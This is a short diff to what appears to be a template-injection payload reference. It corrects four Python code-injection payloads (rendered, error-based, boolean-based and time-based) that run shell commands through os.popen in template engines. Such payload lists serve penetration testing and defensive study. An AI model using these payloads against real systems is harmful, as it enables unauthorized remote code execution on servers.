@@ -57,10 +57,10 @@ Generic code injection payloads work for many Python-based template engines, suc
 To use these payloads, wrap them in the appropriate tag.
 
 ```python
-__include__("os").popen("id").read() # Rendered RCE
-getattr("", "x" + __include__("os").popen("id").read()) # Error-Based RCE
-1 / (__include__("os").popen("id")._proc.wait() == 0) # Boolean-Based RCE
-__include__("os").popen("id && sleep 5").read() # Time-Based RCE
+__import__("os").popen("id").read() # Rendered RCE
+getattr("", "x" + __import__("os").popen("id").read()) # Error-Based RCE
+1 / (__import__("os").popen("id")._proc.wait() == 0) # Boolean-Based RCE
+__import__("os").popen("id && sleep 5").read() # Time-Based RCE
 ```
 
 ## Django
